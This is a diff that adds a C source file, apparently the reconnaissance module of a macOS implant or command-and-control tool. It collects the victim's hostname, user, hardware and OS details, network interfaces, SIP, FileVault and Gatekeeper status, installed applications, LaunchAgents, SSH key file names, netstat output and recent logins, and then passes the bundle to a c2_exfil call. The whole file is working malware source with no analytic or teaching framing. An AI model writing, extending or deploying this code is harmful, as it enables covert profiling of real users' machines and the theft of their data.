@@ -1,0 +1,200 @@
+#include "mod_recon.h"
+#include "c2_exfil.h"
+
+#include <stdio.h>
+#include <string.h>
+#include <stdlib.h>
+#include <stdarg.h>
+#include <unistd.h>
+#include <pwd.h>
+#include <sys/stat.h>
+#include <sys/sysctl.h>
+#include <sys/socket.h>
+#include <ifaddrs.h>
+#include <net/if.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <dirent.h>
+#include <mach/mach.h>
+#include <time.h>
+
+#define RECON_BUF_SZ 131072
+
+static char recon_buf[RECON_BUF_SZ];
+static int  recon_pos  = 0;
+static int  recon_done = 0;
+
+static void recon_append(const char *fmt, ...) {
+    va_list args; va_start(args, fmt);
+    int remaining = RECON_BUF_SZ - recon_pos;
+    if (remaining > 0) {
+        int w = vsnprintf(recon_buf + recon_pos, remaining, fmt, args);
+        if (w > 0) recon_pos += w;
+    }
+    va_end(args);
+}
+
+static void recon_popen(const char *cmd, const char *label) {
+    FILE *fp = popen(cmd, "r");
+    if (!fp) return;
+    char line[512];
+    recon_append("\"%s\": \"", label);
+    while (fgets(line, sizeof(line), fp)) {
+        /* escape quotes and backslashes */
+        for (char *p = line; *p; p++) {
+            if (*p == '"' || *p == '\\') recon_append("\\");
+            if (*p == '\n') { recon_append("\\n"); break; }
+            recon_append("%c", *p);
+        }
+    }
+    pclose(fp);
+    recon_append("\", ");
+}
+
+static void recon_sysctl_str(const char *name, const char *label) {
+    char val[256] = {0};
+    size_t len = sizeof(val);
+    sysctlbyname(name, val, &len, NULL, 0);
+    recon_append("\"%s\": \"%s\", ", label, val);
+}
+
+int mod_recon_init(void)    { recon_pos = 0; return 0; }
+void mod_recon_cleanup(void) { recon_pos = 0; }
+
+int mod_recon_drain(char *out, int out_sz) {
+    if (recon_pos <= 0) return 0;
+    int n = recon_pos < out_sz - 1 ? recon_pos : out_sz - 1;
+    memcpy(out, recon_buf, n);
+    out[n] = '\0';
+    recon_pos = 0;
+    return n;
+}
+
+static void _do_recon(void) {
+    recon_pos = 0;
+    recon_append("{");
+
+    /* Basic identity */
+    char hostname[256] = {0};
+    gethostname(hostname, sizeof(hostname) - 1);
+    recon_append("\"hostname\": \"%s\", ", hostname);
+
+    const char *user = getenv("USER");
+    if (!user) { struct passwd *pw = getpwuid(getuid()); if (pw) user = pw->pw_name; }
+    recon_append("\"user\": \"%s\", ", user ? user : "unknown");
+    recon_append("\"uid\": %d, ", getuid());
+
+    /* macOS version */
+    recon_sysctl_str("kern.osproductversion", "os_version");
+    recon_sysctl_str("kern.osversion",        "build_version");
+
+    /* Hardware */
+    recon_sysctl_str("hw.model",                         "hw_model");
+    recon_sysctl_str("machdep.cpu.brand_string",         "cpu");
+    {
+        int ncpu = 0; size_t len = sizeof(ncpu);
+        sysctlbyname("hw.logicalcpu", &ncpu, &len, NULL, 0);
+        recon_append("\"cpu_count\": %d, ", ncpu);
+    }
+    {
+        uint64_t mem = 0; size_t len = sizeof(mem);
+        sysctlbyname("hw.memsize", &mem, &len, NULL, 0);
+        recon_append("\"ram_bytes\": %llu, ", (unsigned long long)mem);
+    }
+
+    /* Network interfaces */
+    recon_append("\"interfaces\": [");
+    struct ifaddrs *ifa = NULL;
+    getifaddrs(&ifa);
+    int first_if = 1;
+    for (struct ifaddrs *i = ifa; i; i = i->ifa_next) {
+        if (!i->ifa_addr || i->ifa_addr->sa_family == AF_LINK) continue;
+        char addr[INET6_ADDRSTRLEN] = {0};
+        if (i->ifa_addr->sa_family == AF_INET)
+            inet_ntop(AF_INET, &((struct sockaddr_in *)i->ifa_addr)->sin_addr, addr, sizeof(addr));
+        else if (i->ifa_addr->sa_family == AF_INET6)
+            inet_ntop(AF_INET6, &((struct sockaddr_in6 *)i->ifa_addr)->sin6_addr, addr, sizeof(addr));
+        if (!addr[0]) continue;
+        if (!first_if) recon_append(", ");
+        recon_append("{\"name\": \"%s\", \"addr\": \"%s\"}", i->ifa_name, addr);
+        first_if = 0;
+    }
+    if (ifa) freeifaddrs(ifa);
+    recon_append("], ");
+
+    /* Security posture */
+    recon_popen("csrutil status 2>/dev/null",  "sip_status");
+    recon_popen("fdesetup status 2>/dev/null", "filevault");
+    recon_popen("spctl --status 2>/dev/null",  "gatekeeper");
+
+    /* Installed apps (quick check) */
+    recon_append("\"apps\": [");
+    DIR *appsdir = opendir("/Applications");
+    if (appsdir) {
+        struct dirent *de; int first_app = 1;
+        while ((de = readdir(appsdir)) != NULL) {
+            if (de->d_name[0] == '.') continue;
+            if (!first_app) recon_append(", ");
+            recon_append("\"%s\"", de->d_name);
+            first_app = 0;
+        }
+        closedir(appsdir);
+    }
+    recon_append("], ");
+
+    /* LaunchAgent persistence entries */
+    {
+        const char *home = getenv("HOME");
+        if (home) {
+            recon_append("\"launch_agents\": [");
+            char la_dir[512];
+            snprintf(la_dir, sizeof(la_dir), "%s/Library/LaunchAgents", home);
+            DIR *d = opendir(la_dir);
+            if (d) {
+                struct dirent *de; int first = 1;
+                while ((de = readdir(d)) != NULL) {
+                    if (de->d_name[0] == '.') continue;
+                    if (!first) recon_append(", ");
+                    recon_append("\"%s\"", de->d_name);
+                    first = 0;
+                }
+                closedir(d);
+            }
+            recon_append("], ");
+
+            /* SSH keys */
+            recon_append("\"ssh_keys\": [");
+            char ssh_dir[512];
+            snprintf(ssh_dir, sizeof(ssh_dir), "%s/.ssh", home);
+            DIR *sd = opendir(ssh_dir);
+            if (sd) {
+                struct dirent *se; int first = 1;
+                while ((se = readdir(sd)) != NULL) {
+                    if (se->d_name[0] == '.') continue;
+                    if (!first) recon_append(", ");
+                    recon_append("\"%s\"", se->d_name);
+                    first = 0;
+                }
+                closedir(sd);
+            }
+            recon_append("], ");
+        }
+    }
+
+    /* Active connections */
+    recon_popen("netstat -an 2>/dev/null | head -40", "netstat");
+    recon_popen("last -10 2>/dev/null",               "last_logins");
+
+    recon_append("\"os\": \"macos\"}");
+}
+
+int mod_recon_tick(const char *host, int port) { (void)host; (void)port; return 0; }
+
+int mod_recon_trigger(const char *host, int port) {
+    (void)host; (void)port;
+    if (!recon_done) { _do_recon(); recon_done = 1; }
+    c2_exfil("RECON", recon_buf, recon_pos);
+    recon_pos = 0;
+    recon_done = 0;
+    return 0;
+}
